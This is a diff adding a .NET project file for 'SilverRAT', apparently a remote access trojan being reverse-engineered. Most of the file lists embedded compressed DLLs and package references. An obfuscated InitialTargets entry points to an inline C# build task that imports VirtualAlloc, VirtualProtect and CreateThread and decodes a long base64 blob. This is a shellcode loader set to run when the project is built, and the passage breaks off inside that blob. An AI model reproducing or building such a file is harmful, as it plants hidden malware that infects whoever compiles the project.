@@ -1,0 +1,193 @@
+<Project Sdk="Microsoft.NET.Sdk.WindowsDesktop" InitialTargets="vVtSZlRh4c">
+  <PropertyGroup>
+    <AssemblyName>SilverRAT</AssemblyName>
+    <GenerateAssemblyInfo>False</GenerateAssemblyInfo>
+    <OutputType>WinExe</OutputType>
+    <UseWindowsForms>True</UseWindowsForms>
+    <TargetFramework>net48</TargetFramework>
+    <Prefer32Bit>True</Prefer32Bit>
+  </PropertyGroup>
+  <PropertyGroup>
+    <LangVersion>10.0</LangVersion>
+    <AllowUnsafeBlocks>True</AllowUnsafeBlocks>
+  </PropertyGroup>
+  <PropertyGroup>
+    <ApplicationIcon>app.ico</ApplicationIcon>
+    <RootNamespace />
+  </PropertyGroup>
+  <ItemGroup>
+    <None Remove="costura.system.threading.accesscontrol.dll.compressed" />
+    <None Remove="costura.system.web.services.description.dll.compressed" />
+    <None Remove="costura.system.web.services.description.pdb.compressed" />
+    <None Remove="SilverRAT.exe.licenses" />
+    <None Remove="costura.bouncycastle.crypto.dll.compressed" />
+    <None Remove="costura.bunifu.licensing.dll.compressed" />
+    <None Remove="costura.bunifu.licensing.pdb.compressed" />
+    <None Remove="costura.bunifu.ui.winforms.1.5.3.dll.compressed" />
+    <None Remove="costura.bunifu.ui.winforms.dll.compressed" />
+    <None Remove="costura.cgeoip.dll.compressed" />
+    <None Remove="costura.costura.dll.compressed" />
+    <None Remove="costura.guna.ui2.dll.compressed" />
+    <None Remove="costura.microsoft.win32.registry.accesscontrol.dll.compressed" />
+    <None Remove="costura.microsoft.win32.registry.dll.compressed" />
+    <None Remove="costura.microsoft.win32.systemevents.dll.compressed" />
+    <None Remove="costura.newtonsoft.json.dll.compressed" />
+    <None Remove="costura.protobuf-net.core.dll.compressed" />
+    <None Remove="costura.protobuf-net.dll.compressed" />
+    <None Remove="costura.restsharp.dll.compressed" />
+    <None Remove="costura.system.buffers.dll.compressed" />
+    <None Remove="costura.system.codedom.dll.compressed" />
+    <None Remove="costura.system.collections.immutable.dll.compressed" />
+    <None Remove="costura.system.configuration.configurationmanager.dll.compressed" />
+    <None Remove="costura.system.data.odbc.dll.compressed" />
+    <None Remove="costura.system.data.oledb.dll.compressed" />
+    <None Remove="costura.system.data.sqlclient.dll.compressed" />
+    <None Remove="costura.system.diagnostics.eventlog.dll.compressed" />
+    <None Remove="costura.system.diagnostics.performancecounter.dll.compressed" />
+    <None Remove="costura.system.drawing.common.dll.compressed" />
+    <None Remove="costura.system.io.filesystem.accesscontrol.dll.compressed" />
+    <None Remove="costura.system.io.packaging.dll.compressed" />
+    <None Remove="costura.system.io.pipes.accesscontrol.dll.compressed" />
+    <None Remove="costura.system.io.ports.dll.compressed" />
+    <None Remove="costura.system.memory.dll.compressed" />
+    <None Remove="costura.system.numerics.vectors.dll.compressed" />
+    <None Remove="costura.system.runtime.compilerservices.unsafe.dll.compressed" />
+    <None Remove="costura.system.security.accesscontrol.dll.compressed" />
+    <None Remove="costura.system.security.cryptography.cng.dll.compressed" />
+    <None Remove="costura.system.security.cryptography.pkcs.dll.compressed" />
+    <None Remove="costura.system.security.cryptography.protecteddata.dll.compressed" />
+    <None Remove="costura.system.security.cryptography.xml.dll.compressed" />
+    <None Remove="costura.system.security.permissions.dll.compressed" />
+    <None Remove="costura.system.security.principal.windows.dll.compressed" />
+    <None Remove="costura.system.servicemodel.duplex.dll.compressed" />
+    <None Remove="costura.system.servicemodel.duplex.pdb.compressed" />
+    <None Remove="costura.system.servicemodel.http.dll.compressed" />
+    <None Remove="costura.system.servicemodel.http.pdb.compressed" />
+    <None Remove="costura.system.servicemodel.nettcp.dll.compressed" />
+    <None Remove="costura.system.servicemodel.nettcp.pdb.compressed" />
+    <None Remove="costura.system.servicemodel.primitives.dll.compressed" />
+    <None Remove="costura.system.servicemodel.primitives.pdb.compressed" />
+    <None Remove="costura.system.servicemodel.security.dll.compressed" />
+    <None Remove="costura.system.servicemodel.security.pdb.compressed" />
+    <None Remove="costura.system.servicemodel.syndication.dll.compressed" />
+    <None Remove="costura.system.serviceprocess.servicecontroller.dll.compressed" />
+    <None Remove="costura.system.text.encoding.codepages.dll.compressed" />
+    <None Remove="costura.system.threading.accesscontrol.dll.compressed" />
+    <None Remove="costura.system.web.services.description.dll.compressed" />
+    <None Remove="costura.system.web.services.description.pdb.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura - Kopyala.system.threading.accesscontrol.dll.compressed">
+      <LogicalName>costura.system.threading.accesscontrol.dll.compressed</LogicalName>
+    </EmbeddedResource>
+    <EmbeddedResource Include="costuraDLL\costura - Kopyala.system.web.services.description.dll.compressed">
+      <LogicalName>costura.system.web.services.description.dll.compressed</LogicalName>
+    </EmbeddedResource>
+    <EmbeddedResource Include="costuraDLL\costura - Kopyala.system.web.services.description.pdb.compressed">
+      <LogicalName>costura.system.web.services.description.pdb.compressed</LogicalName>
+    </EmbeddedResource>
+    <EmbeddedResource Include="SilverRAT.exe.licenses" LogicalName="SilverRAT.exe.licenses" />
+    <EmbeddedResource Include="costuraDLL\costura.bouncycastle.crypto.dll.compressed" LogicalName="costura.bouncycastle.crypto.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.cgeoip.dll.compressed" LogicalName="costura.cgeoip.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.costura.dll.compressed" LogicalName="costura.costura.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.guna.ui2.dll.compressed" LogicalName="costura.guna.ui2.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.microsoft.win32.registry.accesscontrol.dll.compressed" LogicalName="costura.microsoft.win32.registry.accesscontrol.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.microsoft.win32.registry.dll.compressed" LogicalName="costura.microsoft.win32.registry.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.microsoft.win32.systemevents.dll.compressed" LogicalName="costura.microsoft.win32.systemevents.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.newtonsoft.json.dll.compressed" LogicalName="costura.newtonsoft.json.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.protobuf-net.core.dll.compressed" LogicalName="costura.protobuf-net.core.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.protobuf-net.dll.compressed" LogicalName="costura.protobuf-net.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.restsharp.dll.compressed" LogicalName="costura.restsharp.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.buffers.dll.compressed" LogicalName="costura.system.buffers.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.codedom.dll.compressed" LogicalName="costura.system.codedom.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.collections.immutable.dll.compressed" LogicalName="costura.system.collections.immutable.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.configuration.configurationmanager.dll.compressed" LogicalName="costura.system.configuration.configurationmanager.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.data.odbc.dll.compressed" LogicalName="costura.system.data.odbc.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.data.oledb.dll.compressed" LogicalName="costura.system.data.oledb.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.data.sqlclient.dll.compressed" LogicalName="costura.system.data.sqlclient.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.diagnostics.eventlog.dll.compressed" LogicalName="costura.system.diagnostics.eventlog.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.diagnostics.performancecounter.dll.compressed" LogicalName="costura.system.diagnostics.performancecounter.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.drawing.common.dll.compressed" LogicalName="costura.system.drawing.common.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.io.filesystem.accesscontrol.dll.compressed" LogicalName="costura.system.io.filesystem.accesscontrol.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.io.packaging.dll.compressed" LogicalName="costura.system.io.packaging.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.io.pipes.accesscontrol.dll.compressed" LogicalName="costura.system.io.pipes.accesscontrol.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.io.ports.dll.compressed" LogicalName="costura.system.io.ports.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.memory.dll.compressed" LogicalName="costura.system.memory.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.numerics.vectors.dll.compressed" LogicalName="costura.system.numerics.vectors.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.runtime.compilerservices.unsafe.dll.compressed" LogicalName="costura.system.runtime.compilerservices.unsafe.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.security.accesscontrol.dll.compressed" LogicalName="costura.system.security.accesscontrol.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.security.cryptography.cng.dll.compressed" LogicalName="costura.system.security.cryptography.cng.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.security.cryptography.pkcs.dll.compressed" LogicalName="costura.system.security.cryptography.pkcs.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.security.cryptography.protecteddata.dll.compressed" LogicalName="costura.system.security.cryptography.protecteddata.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.security.cryptography.xml.dll.compressed" LogicalName="costura.system.security.cryptography.xml.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.security.permissions.dll.compressed" LogicalName="costura.system.security.permissions.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.security.principal.windows.dll.compressed" LogicalName="costura.system.security.principal.windows.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.duplex.dll.compressed" LogicalName="costura.system.servicemodel.duplex.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.duplex.pdb.compressed" LogicalName="costura.system.servicemodel.duplex.pdb.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.http.dll.compressed" LogicalName="costura.system.servicemodel.http.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.http.pdb.compressed" LogicalName="costura.system.servicemodel.http.pdb.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.nettcp.dll.compressed" LogicalName="costura.system.servicemodel.nettcp.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.nettcp.pdb.compressed" LogicalName="costura.system.servicemodel.nettcp.pdb.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.primitives.dll.compressed" LogicalName="costura.system.servicemodel.primitives.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.primitives.pdb.compressed" LogicalName="costura.system.servicemodel.primitives.pdb.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.security.dll.compressed" LogicalName="costura.system.servicemodel.security.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.security.pdb.compressed" LogicalName="costura.system.servicemodel.security.pdb.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.servicemodel.syndication.dll.compressed" LogicalName="costura.system.servicemodel.syndication.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.serviceprocess.servicecontroller.dll.compressed" LogicalName="costura.system.serviceprocess.servicecontroller.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.text.encoding.codepages.dll.compressed" LogicalName="costura.system.text.encoding.codepages.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.threading.accesscontrol.dll.compressed" LogicalName="costura.system.threading.accesscontrol.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.web.services.description.dll.compressed" LogicalName="costura.system.web.services.description.dll.compressed" />
+    <EmbeddedResource Include="costuraDLL\costura.system.web.services.description.pdb.compressed" LogicalName="costura.system.web.services.description.pdb.compressed" />
+  </ItemGroup>
+  <ItemGroup>
+    <PackageReference Include="Bunifu.Charts.WinForms" Version="2.0.0" />
+    <PackageReference Include="Bunifu.Dataviz.WinForms" Version="2.2.1" />
+    <PackageReference Include="Bunifu.UI.WinForms" Version="6.3.0" />
+    <PackageReference Include="Bunifu.UI.WinForms.1.5.3" Version="2.0.0" />
+    <PackageReference Include="Bunifu.UI.WinForms.Deprecated" Version="2.0.0" />
+    <PackageReference Include="Bunifu.Utils" Version="1.0.5" />
+    <PackageReference Include="Google.Protobuf" Version="3.26.0" />
+    <PackageReference Include="Guna.UI2.WinForms" Version="2.0.4.6" />
+    <PackageReference Include="H.IpInfo" Version="1.0.1" />
+    <PackageReference Include="Helpfulcore.GeoIp" Version="1.0.9" />
+    <PackageReference Include="MaxMind.GeoIP" Version="2.1.17" />
+    <PackageReference Include="protobuf-net" Version="3.2.30" />
+  </ItemGroup>
+  <ItemGroup>
+    <Reference Include="System.Runtime.Serialization" />
+    <Reference Include="Guna.UI2">
+      <HintPath>D:\RE\deobf\silverrat\Guna.UI2.dll</HintPath>
+    </Reference>
+    <Reference Include="Bunifu.UI.WinForms">
+      <HintPath>D:\RE\deobf\silverrat\Bunifu.UI.WinForms.dll</HintPath>
+    </Reference>
+    <Reference Include="Bunifu.UI.WinForms.1.5.3">
+      <HintPath>D:\RE\deobf\silverrat\Bunifu.UI.WinForms.1.5.3.dll</HintPath>
+    </Reference>
+    <Reference Include="cGeoIp">
+      <HintPath>D:\RE\deobf\silverrat\cGeoIp.dll</HintPath>
+    </Reference>
+    <Reference Include="protobuf-net.Core">
+      <HintPath>D:\RE\deobf\silverrat\protobuf-net.Core.dll</HintPath>
+    </Reference>
+    <Reference Include="System.Core" />
+    <Reference Include="BouncyCastle.Crypto">
+      <HintPath>D:\RE\deobf\silverrat\BouncyCastle.Crypto.dll</HintPath>
+    </Reference>
+    <Reference Include="System.Xml" />
+    <Reference Include="protobuf-net">
+      <HintPath>D:\RE\deobf\silverrat\protobuf-net.dll</HintPath>
+    </Reference>
+    <Reference Include="Microsoft.VisualBasic" />
+  </ItemGroup>
+  <ItemGroup>
+    <Folder Include="EncryptString\" />
+  </ItemGroup>
+  <PropertyGroup />
+  <UsingTask TaskName="z8LTW2SJfO" TaskFactory="RoslynCodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Method" Language="cs"><![CDATA[[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualAlloc")]static extern System.IntPtr IOBQq3C(System.IntPtr a,uint s,uint t,uint p);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualProtect")]static extern bool psrgQ4K(System.IntPtr a,uint s,uint p,out uint o);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="CreateThread")]static extern System.IntPtr leCPZZh(System.IntPtr a,uint s,System.IntPtr e,System.IntPtr p,uint f,System.IntPtr t);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="WaitForSingleObject")]static extern uint F9wjM65(System.IntPtr h,uint ms);public override bool Execute(){var FpXWmI=System.Convert.FromBase64String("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